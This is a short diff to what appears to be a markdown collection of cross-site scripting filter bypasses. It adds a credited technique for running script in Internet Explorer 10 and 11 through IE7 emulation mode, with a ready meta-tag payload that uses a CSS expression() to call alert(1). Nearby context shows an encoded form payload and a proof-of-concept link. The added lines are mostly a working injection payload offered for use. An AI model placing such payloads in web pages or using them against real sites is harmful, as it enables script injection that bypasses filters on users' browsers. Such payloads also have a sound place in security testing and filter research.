@@ -41,6 +41,13 @@ ZN%5B%5BJmZ%5EJZJ%5B%5B%5BZJ%5B%5B%5BZM%5B%5B%5B%5BN%7FM%7FNmN%7F%5D%7F%5DM%5Dn"
 </form>
 ```
 
+Orenhafif's second bypass with expressions in IE 10 by using the iE7 emulate mode, It would also work with IE11 in Intranet zone only. 
+
+```
+
+<meta content='ThisIsAbout=EmulateIE7' http-equiv='x-ua-compatible' style='width:expression(alert(1))' > 
+
+```
 @0x6D6172696F & @rafaybaloch [PoC](http://tinyurl.com/kptymx9)
 
 ```
